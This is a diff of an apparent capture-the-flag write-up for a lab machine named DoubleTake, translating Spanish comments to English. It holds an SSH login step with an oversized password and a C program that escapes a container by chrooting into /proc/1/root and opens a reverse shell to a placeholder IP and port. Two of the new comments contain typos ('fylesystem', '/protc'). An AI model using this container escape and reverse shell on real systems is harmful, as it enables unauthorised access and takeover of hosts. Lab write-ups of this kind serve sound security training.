@@ -163,7 +163,7 @@ python3 -c 'print("m"*257)'
 We copy the `output` of the command and attempt to log in via `SSH` as the `alpine` user:
 
 ``` bash
-ssh alpine@doubletake.htb # Contraseña >= 257 bytes && <= 1024 bytes
+ssh alpine@doubletake.htb # Password >= 257 bytes && <= 1024 bytes
 ```
 
 ![Estableciendo conexión como el usuario alpine por SSH](images/7_DoubleTake-ssh-connection.png.png)
@@ -227,10 +227,9 @@ On our attacker machine, we can create a `script` capable of modifying the root 
 
 int main(int argc, char *argv[]) {
 
-  mount("proc", "/proc", "proc", 0, NULL); // Montar el VFS en /proc
-
-  chroot("/proc/1/root"); // Cambiar la raíz del contenedor a la del host
-  chdir("/"); // Cambiar nuestro directorio de trabajo a la nueva raíz
+  mount("proc", "/proc", "proc", 0, NULL); // Mount the proc fylesystem at /protc
+  chroot("/proc/1/root"); // Change the root container to the host one
+  chdir("/"); // Change the current work directory to the new root path
   execl("/bin/bash", "bash", "-c", "bash -i >& /dev/tcp/IP/PORT 0>&1", NULL);
   
   return 1;
